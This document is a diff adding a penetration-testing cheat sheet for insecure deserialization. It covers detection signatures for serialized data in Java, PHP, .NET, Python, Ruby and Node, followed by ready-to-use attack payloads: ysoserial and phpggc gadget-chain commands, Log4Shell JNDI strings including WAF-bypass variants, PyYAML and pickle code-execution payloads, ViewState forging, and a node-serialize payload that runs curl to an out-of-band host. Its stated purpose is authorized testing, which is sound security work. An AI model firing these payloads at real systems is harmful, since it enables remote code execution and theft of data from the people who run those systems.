@@ -1,0 +1,66 @@
+# Insecure Deserialization — detection + gadget-chain starting points
+# High-impact (often RCE) but stack-specific. Identify the format first, then use
+# the right gadget tool. Authorized targets only. Confirm OOB before believing RCE.
+
+# ── 0. Spot serialized blobs in requests ──────────────────────────────────────
+# Java:    rO0AB...            (base64 of 0xAC ED 00 05 hex "ac ed 00 05")
+# Java hex: ac ed 00 05
+# PHP:     O:8:"stdClass":...  a:...  s:...  (look in cookies, params, hidden fields)
+# .NET:    AAEAAAD/////...     (BinaryFormatter base64)  or ObjectStateFormatter
+#          __VIEWSTATE= ...    (ASP.NET ViewState)
+# Python:  gASV... (pickle base64, protocol marker 0x80) or "cos\nsystem\n" (pickle 0)
+# Ruby:    \x04\x08 (Marshal)   YAML with !ruby/object
+# Node:    _$$ND_FUNC$$_ (node-serialize), or JSON with __proto__ (see prototype_pollution.txt)
+
+# ── JAVA — ysoserial ──────────────────────────────────────────────────────────
+# java -jar ysoserial.jar CommonsCollections5 'curl http://OOB/`id`' | base64
+# Common chains: CommonsCollections1-7, CommonsBeanutils1, Spring1/2, Hibernate1,
+#   JRMPClient, URLDNS (safe detection — only triggers a DNS lookup):
+# java -jar ysoserial.jar URLDNS "http://OOB.interactsh.com" | base64   # DETECTION, no RCE
+# Inject the blob where the Java object is read (cookie, param, RMI, JMX, T3, JMS).
+# Tools: ysoserial, marshalsec (JNDI/LDAP for Log4Shell-style), SerializationDumper.
+
+# ── JAVA JNDI / Log4Shell family (JNDI injection) ─────────────────────────────
+${jndi:ldap://OOB.interactsh.com/a}
+${jndi:rmi://OOB/a}
+${jndi:dns://OOB/a}
+${${lower:j}ndi:${lower:l}dap://OOB/a}        # WAF bypass (Log4j CVE-2021-44228)
+${${::-j}${::-n}${::-d}${::-i}:ldap://OOB/a}
+# Put in: User-Agent, X-Forwarded-For, Referer, any logged field, form inputs.
+# Serve the gadget with marshalsec LDAP/RMI + a payload class.
+
+# ── PHP — phpggc (gadget chains) ──────────────────────────────────────────────
+# phpggc Monolog/RCE1 system id -b        # base64 gadget for Monolog
+# Chains: Laravel/RCE*, Symfony/RCE*, Monolog/RCE*, Guzzle/* (SSRF/FW), WordPress/*
+# Manual PHP object injection — if __wakeup/__destruct/__toString reach a sink:
+O:4:"Evil":1:{s:3:"cmd";s:2:"id";}
+# phar:// deserialization (file ops on attacker phar trigger __wakeup):
+#   upload a polyglot phar (JPG+phar), then any file op on phar://uploaded.jpg
+
+# ── .NET — ysoserial.net ───────────────────────────────────────────────────────
+# ysoserial.exe -f BinaryFormatter -g TypeConfuseDelegate -c "calc" -o base64
+# ViewState (no MAC / known machineKey):
+#   ysoserial.exe -p ViewState -g TextFormattingRunProperties -c "cmd" --path="/x.aspx" --apppath="/" --decryptionalg=... --validationkey=...
+# Formatters to target: BinaryFormatter, LosFormatter, ObjectStateFormatter,
+#   NetDataContractSerializer, Json.NET (TypeNameHandling.All), ServiceStack.
+
+# ── Python — pickle / PyYAML / jsonpickle ─────────────────────────────────────
+# pickle RCE (run only against your own lab to understand it):
+#   class E: def __reduce__(self): return (__import__('os').system,('id',))
+#   base64.b64encode(pickle.dumps(E()))   → send where the app pickle.loads()
+# PyYAML (yaml.load without SafeLoader):
+!!python/object/apply:os.system ["id"]
+!!python/object/apply:subprocess.check_output [["id"]]
+
+# ── Ruby — Marshal / YAML ──────────────────────────────────────────────────────
+# universal RCE gadget via Marshal.load (Rails secret / cookie):
+# --- !ruby/object:Gem::Requirement  ... (use the known universal YAML gadget)
+# Tools: universal_rce gadget, rails_secret → cookie forgery.
+
+# ── Node.js ────────────────────────────────────────────────────────────────────
+# node-serialize unserialize() IIFE RCE:
+{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('curl http://OOB/`id`')}()"}
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Use a DNS/HTTP OOB gadget (URLDNS, jndi:dns) FIRST — a callback proves the sink
+# deserializes attacker data. Only then try an RCE chain. Report with the OOB hit.
